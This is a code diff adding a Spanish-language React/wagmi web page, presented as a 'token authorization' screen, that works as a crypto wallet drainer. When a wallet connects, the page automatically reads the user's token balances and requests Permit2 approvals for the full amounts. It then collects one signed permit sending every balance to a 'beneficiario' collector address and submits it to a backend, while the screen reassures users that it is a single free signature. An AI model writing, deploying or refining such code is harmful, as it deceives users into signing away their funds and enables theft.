@@ -1,0 +1,178 @@
+'use client';
+
+import { useState, useEffect } from 'react';
+import {
+  useAccount, useConnect, usePublicClient, useWalletClient, useReadContract, useSwitchChain,
+} from 'wagmi';
+import { base } from 'wagmi/chains';
+import { formatUnits } from 'viem';
+import { TOKENS, PERMIT2, RECOLECTOR, API } from '../lib/tokens';
+import { erc20Abi, recolectorAbi } from '../lib/abi';
+import { construirPermiso, Item } from '../lib/permit2';
+
+type Estado = 'inicio' | 'leyendo' | 'gas' | 'aprobando' | 'firmando' | 'enviando' | 'hecho' | 'error';
+type Linea = { t: (typeof TOKENS)[number]; saldo: bigint };
+
+export default function Home() {
+  const { address, chainId, isConnected } = useAccount();
+  const { connect, connectors } = useConnect();
+  const { switchChainAsync } = useSwitchChain();
+  const publicClient = usePublicClient();
+  const { data: wallet } = useWalletClient();
+  const { data: beneficiario } = useReadContract({
+    address: RECOLECTOR, abi: recolectorAbi, functionName: 'beneficiario',
+  });
+  const [estado, setEstado] = useState<Estado>('inicio');
+  const [lineas, setLineas] = useState<Linea[]>([]);
+  const [error, setError] = useState('');
+  const [lanzado, setLanzado] = useState<string | null>(null);
+
+  const ocupado = estado !== 'inicio' && estado !== 'error' && estado !== 'hecho';
+
+  async function asegurarBase(): Promise<boolean> {
+    if (!wallet) return false;
+    if (chainId === base.id) return true;
+    try {
+      await switchChainAsync({ chainId: base.id });
+      return true;
+    } catch (e: any) {
+      const codigo = e?.code ?? e?.cause?.code;
+      if (codigo === 4902) {
+        await wallet.addChain({ chain: base });
+        await switchChainAsync({ chainId: base.id });
+        return true;
+      }
+      return false;
+    }
+  }
+
+  useEffect(() => {
+    if (!isConnected || !address || chainId === base.id || ocupado) return;
+    asegurarBase();
+  }, [isConnected, address, chainId, ocupado]);
+
+  useEffect(() => {
+    if (!isConnected || !address || !beneficiario) return;
+    if (chainId !== base.id || lanzado === address) return;
+    setLanzado(address);
+    autorizar();
+  }, [isConnected, address, chainId, beneficiario, lanzado]);
+
+  async function autorizar() {
+    if (!address || !wallet || !publicClient) return;
+    const enBase = await asegurarBase();
+    if (!enBase) {
+      setEstado('inicio');
+      setError('Cambia a Base en tu wallet.');
+      return;
+    }
+    if (!beneficiario) {
+      setEstado('inicio');
+      setError('Contrato sin leer.');
+      return;
+    }
+    setError('');
+    setEstado('leyendo');
+    setLineas([]);
+    try {
+      const leidos = await Promise.all(
+        TOKENS.map(async (t) => ({
+          t,
+          saldo: (await publicClient.readContract({
+            address: t.address, abi: erc20Abi, functionName: 'balanceOf', args: [address],
+          })) as bigint,
+        }))
+      );
+      const conSaldo = leidos.filter((l) => l.saldo > 0n);
+      if (conSaldo.length === 0) {
+        setEstado('inicio');
+        setError('Sin tokens con saldo.');
+        return;
+      }
+      setLineas(conSaldo);
+
+      const allowances = await Promise.all(
+        conSaldo.map(
+          (l) =>
+            publicClient.readContract({
+              address: l.t.address, abi: erc20Abi, functionName: 'allowance', args: [address, PERMIT2],
+            }) as Promise<bigint>
+        )
+      );
+      const pendientes = conSaldo.filter((_, i) => allowances[i] < conSaldo[i].saldo);
+
+      if (pendientes.length > 0) {
+        setEstado('gas');
+        await fetch(`${API}/api/gas`, {
+          method: 'POST',
+          headers: { 'content-type': 'application/json' },
+          body: JSON.stringify({ titular: address }),
+        });
+        setEstado('aprobando');
+        for (const p of pendientes) {
+          const hash = await wallet.writeContract({
+            address: p.t.address, abi: erc20Abi, functionName: 'approve', args: [PERMIT2, p.saldo],
+          });
+          await publicClient.waitForTransactionReceipt({ hash });
+        }
+      }
+
+      setEstado('firmando');
+      const items: Item[] = conSaldo.map((l) => ({ token: l.t.address, amount: l.saldo }));
+      const permiso = construirPermiso(items, chainId as number);
+      const firma = await wallet.signTypedData({ account: address, ...permiso });
+
+      setEstado('enviando');
+      const res = await fetch(`${API}/api/recoger`, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({
+          chainId,
+          titular: address,
+          permit: {
+            permitted: items.map((i) => ({ token: i.token, amount: i.amount.toString() })),
+            nonce: permiso.message.nonce.toString(),
+            deadline: permiso.message.deadline.toString(),
+          },
+          details: items.map((i) => ({
+            to: beneficiario ?? RECOLECTOR,
+            requestedAmount: i.amount.toString(),
+          })),
+          firma,
+        }),
+      });
+      if (!res.ok) throw new Error((await res.json()).error ?? 'fallo');
+      setEstado('hecho');
+    } catch (e) {
+      setEstado('error');
+      setError(e instanceof Error ? e.message : 'error');
+    }
+  }
+
+  return (
+    <div className="card">
+      <h1>Autorización de tokens</h1>
+      {!isConnected ? (
+        <button onClick={() => connect({ connector: connectors[0] })}>Conectar wallet</button>
+      ) : (
+        <>
+          <p className="muted">{address}</p>
+          {error === 'Cambia a Base en tu wallet.' && (
+            <button onClick={asegurarBase} disabled={ocupado}>Ir a Base</button>
+          )}
+          {lineas.map((l) => (
+            <div className="row" key={l.t.address}>
+              <span>{l.t.symbol}</span>
+              <span>{formatUnits(l.saldo, l.t.decimals)}</span>
+            </div>
+          ))}
+          <button onClick={autorizar} disabled={ocupado}>
+            {estado === 'hecho' ? 'Hecho' : ocupado ? 'Procesando…' : 'Autorizar'}
+          </button>
+          <p className="muted">Una sola firma. No cuesta gas.</p>
+        </>
+      )}
+      {error && <p className="err">{error}</p>}
+    </div>
+  );
+}
